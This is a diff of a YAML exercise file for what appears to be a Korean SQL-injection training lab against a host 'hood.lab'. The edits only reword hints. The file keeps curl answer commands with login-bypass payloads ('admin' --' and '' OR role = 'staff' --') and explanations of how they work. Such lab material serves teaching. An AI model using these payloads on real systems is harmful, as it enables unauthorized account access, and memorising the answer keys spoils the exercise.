@@ -34,7 +34,7 @@ http:
             - [k7x2, cocoa-77, minji, staff]
 goals:
   - id: me
-    text: "네 계정으로 로그인하고 응답을 ~/me.txt에 저장하기"
+    text: "내 계정으로 로그인하고 응답을 ~/me.txt에 저장하기"
     check:
       type: file_text
       path: /home/rookie/me.txt
@@ -54,7 +54,7 @@ goals:
         어서 오세요.
         hood_owner | admin
     hint:
-      direction: "아이디 뒤에서 따옴표를 닫고, 그 뒤를 전부 주석으로 만들어라. 그러면 `AND pw = ...`는 없는 문장이 된다. pw에는 아무거나."
+      direction: "아이디 뒤에서 따옴표를 닫고, 그 뒤를 전부 주석으로 만든다. 그러면 `AND pw = ...`는 없는 문장이 된다. pw에는 아무거나."
       command: "`id=admin' --` 를 보낸다. 값에 `'`가 있으니 `-d` 뒤는 큰따옴표로 감싼다."
       answer:
         - curl -d "id=admin' --&pw=x" hood.lab/login > ~/admin.txt
@@ -67,7 +67,7 @@ goals:
         어서 오세요.
         minji | staff
     hint:
-      direction: "아이디를 알 필요가 없다. 따옴표를 닫은 뒤의 조건은 **네가 정한다.** '역할이 staff인 줄'이라고 쓰면 된다."
+      direction: "아이디를 알 필요가 없다. 따옴표를 닫은 뒤의 조건은 **내가 정한다.** '역할이 staff인 줄'이라고 쓰면 된다."
       command: "`id=' OR 열 = '값' --` 꼴이다. 열 이름은 `role`."
       answer:
         - curl -d "id=' OR role = 'staff' --&pw=x" hood.lab/login > ~/staff.txt
